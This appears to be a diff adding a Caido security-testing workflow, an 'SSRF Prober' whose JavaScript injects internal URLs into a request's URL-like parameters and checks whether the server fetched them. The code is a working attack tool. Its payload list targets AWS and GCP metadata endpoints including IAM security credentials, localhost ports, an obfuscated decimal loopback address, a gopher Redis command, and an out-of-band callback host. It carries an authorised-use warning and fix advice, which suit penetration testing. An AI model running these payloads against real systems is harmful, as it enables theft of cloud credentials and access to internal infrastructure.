@@ -1,0 +1,91 @@
+{
+  "description": "Injects internal/metadata URLs into URL-like parameters and looks for signals that the SERVER fetched them: - Cloud metadata responses (AWS/GCP/Azure) reflected in the body. - Localhost/known-port responses. - Timing differences (a filtered/dropped internal host hangs vs a fast",
+  "edition": 2,
+  "graph": {
+    "edges": [
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 0
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 2
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 2
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      }
+    ],
+    "nodes": [
+      {
+        "alias": "active_start",
+        "definition_id": "caido/active-start",
+        "display": {
+          "x": 80,
+          "y": 40
+        },
+        "id": 0,
+        "inputs": [],
+        "name": "Active Start",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "active_end",
+        "definition_id": "caido/active-end",
+        "display": {
+          "x": 80,
+          "y": 340
+        },
+        "id": 1,
+        "inputs": [],
+        "name": "Active End",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "javascript",
+        "definition_id": "caido/http-code-js",
+        "display": {
+          "x": 80,
+          "y": 180
+        },
+        "id": 2,
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$active_start.request",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "response",
+            "value": {
+              "data": "$active_start.response",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "code",
+            "value": {
+              "data": "/**\n * ============================================================================\n *  ACTIVE WORKFLOW \u2014 SSRF Prober\n * ============================================================================\n *  WHAT IT DOES\n *    Injects internal/metadata URLs into URL-like parameters and looks for\n *    signals that the SERVER fetched them:\n *      - Cloud metadata responses (AWS/GCP/Azure) reflected in the body.\n *      - Localhost/known-port responses.\n *      - Timing differences (a filtered/dropped internal host hangs vs a fast\n *        rejected external one).\n *    For blind SSRF you need an out-of-band (OOB) server \u2014 set OOB below to your\n *    interactsh host and watch for a callback.\n *\n *  HOW TO RUN\n *    Right-click request -> Run workflow -> SSRF Prober.\n *\n *  \u26a0 Authorised targets only. SSRF can reach internal infrastructure.\n *\n *  @param {HttpInput} input\n *  @param {SDK} sdk\n * ============================================================================\n */\nexport async function run({ request }, sdk) {\n  if (!request) { sdk.console.log(\"SSRF Prober: no request.\"); return; }\n\n  // Put YOUR interactsh / collaborator host here for blind-SSRF callbacks.\n  const OOB = \"YOUR-OOB-ID.oast.fun\";\n\n  const bodyToString = (body) => {\n    if (!body) return \"\";\n    try { if (typeof body.toText === \"function\") return body.toText(); } catch (e) {}\n    try { if (typeof body.toRaw === \"function\") return sdk.asString(body.toRaw()); } catch (e) {}\n    try { return sdk.asString(body); } catch (e) {}\n    return String(body);\n  };\n\n  // Internal targets + metadata endpoints + the OOB canary.\n  const targets = [\n    [`http://169.254.169.254/latest/meta-data/`, /ami-id|instance-id|iam\\/|hostname|public-keys/],         // AWS IMDSv1\n    [`http://169.254.169.254/latest/meta-data/iam/security-credentials/`, /Role|AccessKeyId/],\n    [`http://metadata.google.internal/computeMetadata/v1/`, /computeMetadata|instance|project/],            // GCP\n    [`http://127.0.0.1:80/`, /./],\n    [`http://127.0.0.1:22/`, /SSH-|OpenSSH/],\n    [`http://localhost/`, /./],\n    [`http://[::1]/`, /./],\n    [`http://2130706433/`, /./],              // decimal 127.0.0.1\n    [`http://${OOB}/ssrf-canary`, /./],        // blind: check your OOB server\n    [`gopher://127.0.0.1:6379/_INFO`, /redis_version|./i],\n  ];\n\n  const URLISH = /\\b(url|uri|link|src|source|dest|target|callback|webhook|feed|host|domain|site|fetch|load|image|img|avatar|next|redirect|proxy|forward|path|file|document|open|window)\\b/i;\n\n  const sendWithParam = async (paramName, payload) => {\n    const spec = request.toSpec();\n    const query = request.getQuery() || \"\";\n    const parts = query.split(\"&\").filter(Boolean);\n    let replaced = false;\n    const rebuilt = parts.map((p) => {\n      const eq = p.indexOf(\"=\");\n      const name = eq === -1 ? p : p.slice(0, eq);\n      if (name === paramName) { replaced = true; return name + \"=\" + encodeURIComponent(payload); }\n      return p;\n    });\n    if (!replaced) rebuilt.push(paramName + \"=\" + encodeURIComponent(payload));\n    const newQuery = rebuilt.join(\"&\");\n    try { spec.setQuery(newQuery); }\n    catch (e) { try { spec.setPath(request.getPath() + \"?\" + newQuery); } catch (e2) {} }\n    const t0 = Date.now();\n    const res = await sdk.requests.send(spec);\n    return { res, ms: Date.now() - t0 };\n  };\n\n  const query = request.getQuery() || \"\";\n  let names = query.split(\"&\").filter(Boolean).map((p) => (p.indexOf(\"=\") === -1 ? p : p.slice(0, p.indexOf(\"=\"))));\n  const preferred = names.filter((n) => URLISH.test(n));\n  if (preferred.length) names = preferred;\n  if (!names.length) { sdk.console.log(\"SSRF Prober: no query params (also try JSON body url fields).\"); return; }\n\n  for (const name of names) {\n    for (const [payload, sig] of targets) {\n      let r;\n      try { r = await sendWithParam(name, payload); } catch (e) { continue; }\n      const body = bodyToString(r.res.response.getBody());\n      if (sig.test(body) && payload.indexOf(\"169.254\") !== -1) {\n        sdk.console.log(`[SSRF] param \"${name}\" fetched metadata: ${payload}`);\n        await sdk.findings.create({\n          title: `SSRF \u2014 cloud metadata reachable via param \"${name}\"`,\n          description:\n            `Param \"${name}\" on ${request.getPath()} caused the server to fetch ${payload} and the ` +\n            `response contained metadata signatures. This often yields cloud credentials (escalate to ` +\n            `IAM keys). Fix: block internal ranges, use an allow-list of hosts, disable IMDSv1 (require ` +\n            `IMDSv2), and resolve+validate the final IP after redirects.`,\n          reporter: \"Active: SSRF Prober\",\n          request: r.res.request,\n        });\n        return;\n      }\n    }\n  }\n  sdk.console.log(`SSRF Prober: no direct hit. For BLIND SSRF, set OOB to your interactsh host and watch for a DNS/HTTP callback to /ssrf-canary.`);\n}\n",
+              "kind": "string"
+            }
+          }
+        ],
+        "name": "Javascript",
+        "version": "0.1.0"
+      }
+    ]
+  },
+  "id": "bdff6f37-ef91-4f89-8010-655e6e391bd4",
+  "kind": "active",
+  "name": "SSRF Prober"
+}
